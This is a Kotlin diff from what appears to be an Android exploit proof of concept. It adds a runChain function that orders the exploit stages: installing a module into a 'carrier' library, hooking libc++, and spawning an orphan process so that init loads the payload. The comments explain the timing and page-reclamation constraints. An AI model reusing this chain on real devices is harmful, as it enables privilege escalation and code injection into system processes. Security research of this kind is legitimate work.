@@ -546,6 +546,27 @@ fun hookLibcxx(ctx: Context): String = install(
         }
     }
 
+    /**
+     * The whole chain, in the order that matters: the module has to be in the
+     * carrier before the hook goes in, and the orphan has to be spawned right
+     * after that -- the payload opens the carrier the moment init calls sentry,
+     * and a page reclaimed in between would come back as the original .so.
+     *
+     * `log` is the caller's sink: RunActivity writes it to the payload log so
+     * the run screen shows it.  Running this from anywhere else gives logcat
+     * only, which is exactly the mistake that made the first device runs
+     * unreadable.
+     */
+    fun runChain(ctx: Context, log: (String) -> Unit) {
+        log(bridgeInstall(ctx))
+        log(bridgeWriteCarrier(ctx))
+        log(hookLibcxxStage2(ctx))
+        val t0 = System.currentTimeMillis()
+        spawnOrphan()
+        Thread.sleep(4000)
+        log("df-chain: triggered, waited ${System.currentTimeMillis() - t0} ms")
+    }
+
     /** The verdict has to survive a panic that takes logcat with it. */
     private fun persist(ctx: Context, line: String) {
         runCatching {
